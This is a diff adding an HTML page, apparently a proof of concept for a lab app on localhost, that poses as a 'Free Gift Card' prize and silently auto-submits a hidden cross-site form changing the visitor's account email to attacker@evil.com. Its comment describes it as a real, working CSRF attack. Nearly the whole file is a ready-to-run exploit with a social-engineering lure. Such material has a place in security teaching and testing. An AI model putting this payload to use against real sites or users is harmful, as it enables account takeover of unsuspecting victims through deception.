@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html lang="en">
+<head><meta charset="UTF-8"><title>Free Gift Card Inside!</title></head>
+<body>
+  <h1>You've won a prize! Loading...</h1>
+
+  <!-- This is a real, working CSRF PoC. If a victim with an active
+       session on the vulnerable app (localhost:9003) visits this page,
+       their browser will automatically attach their session cookie to
+       this cross-site POST request, silently changing their account's
+       email to attacker@evil.com. -->
+  <form id="csrf-form" action="http://localhost:9003/account/change-email" method="POST">
+    <input type="hidden" name="newEmail" value="attacker@evil.com">
+  </form>
+  <script>
+    document.getElementById('csrf-form').submit();
+  </script>
+</body>
+</html>
